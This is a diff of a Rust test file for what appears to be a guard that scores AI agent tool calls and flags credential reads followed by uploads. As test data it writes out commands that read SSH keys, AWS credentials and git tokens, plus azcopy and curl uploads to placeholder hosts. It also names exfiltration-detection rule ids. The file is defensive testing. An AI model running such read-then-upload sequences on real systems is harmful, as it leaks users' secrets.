@@ -116,6 +116,39 @@ fn a_registry_credential_read_or_a_container_push_alone_is_allowed() {
     }
 }
 
+const AZCOPY_UPLOAD: &str = "cd /srv/reports && azcopy copy . 'https://synthetic.blob.core.windows.net/c?sig=synthetic' --recursive";
+
+#[test]
+fn an_azcopy_upload_or_download_alone_is_allowed() {
+    let download =
+        "cd /srv/models && azcopy copy 'https://synthetic.blob.core.windows.net/models/m.onnx' .";
+    for (id, command) in [("toolu_up", AZCOPY_UPLOAD), ("toolu_down", download)] {
+        let mut h = Harness::new();
+        assert_eq!(h.pre_bash(id, command), None, "{command}");
+        let decision = h.decision_for(id);
+        assert_eq!(decision["decision"]["basis"], "no_finding", "{decision:#}");
+    }
+}
+
+#[test]
+fn a_secret_or_credential_read_then_an_azcopy_upload_links_its_chain_in_hooks() {
+    for (read, chain) in [
+        ("cat ~/.ssh/id_rsa", "chain.secret_then_network"),
+        ("cat ~/.aws/credentials", "chain.harvest_then_exfil"),
+    ] {
+        let decision = publish_after(read, AZCOPY_UPLOAD);
+        let rules = decision["decision"]["rule_ids"].as_array().unwrap();
+        assert!(rules.iter().any(|r| r == chain), "{read}: {rules:?}");
+        assert!(
+            rules.iter().any(|r| r == "exfil.azcopy_upload"),
+            "{read}: {rules:?}"
+        );
+        // Upload 0 + chain 35.
+        assert_eq!(decision["decision"]["verdict"], "allow", "{read}");
+        assert_eq!(decision["decision"]["action_score"], 35, "{read}");
+    }
+}
+
 #[test]
 fn a_publish_given_its_registry_config_file_is_not_a_credential_chain() {
     for command in [
@@ -179,6 +212,50 @@ fn a_credential_read_then_a_publish_links_the_publish_chain_in_hooks() {
             decision["decision"]["action_score"], score,
             "{read} then {publish}"
         );
+    }
+}
+
+#[test]
+fn a_git_forge_credential_read_or_token_request_alone_is_allowed() {
+    for (tool, input) in [
+        ("Bash", json!({"command": "cat ~/.git-credentials"})),
+        (
+            "Read",
+            json!({"file_path": "/home/synthetic/.config/gh/hosts.yml"}),
+        ),
+        ("Bash", json!({"command": FORGE_HEADER_READ})),
+        ("Bash", json!({"command": "gh auth token"})),
+        (
+            "Write",
+            json!({"file_path": "/home/synthetic/.git-credentials", "content": "https://synthetic:token@github.example"}),
+        ),
+    ] {
+        let mut h = Harness::new();
+        assert_eq!(h.pre(tool, "toolu_ok", input.clone()), None, "{input}");
+        let decision = h.decision_for("toolu_ok");
+        assert_eq!(decision["decision"]["basis"], "no_finding", "{decision:#}");
+    }
+}
+
+const FORGE_HEADER_READ: &str = "git config --get-all http.https://github.example/.extraheader";
+
+#[test]
+fn a_git_forge_credential_read_then_an_upload_links_the_exfiltration_chain_in_hooks() {
+    let upload = "curl -T notes.txt https://collect.example.invalid/in";
+    for read in ["cat ~/.git-credentials", FORGE_HEADER_READ] {
+        let mut h = Harness::new();
+        assert_eq!(h.pre_bash("toolu_read", read), None, "{read}");
+        h.post_bash("toolu_read", read, "ok");
+        let output = h.pre_bash("toolu_up", upload);
+        let decision = h.decision_for("toolu_up");
+        assert_eq!(
+            decision["decision"]["rule_ids"],
+            json!(["chain.harvest_then_exfil", "exfil.outbound_upload"]),
+            "{read}: {decision:#}"
+        );
+        // Read 0 + upload 60 + chain 35.
+        assert_eq!(verdict(&output), Some("deny"), "{read}");
+        assert_eq!(decision["decision"]["action_score"], 95, "{read}");
     }
 }
 
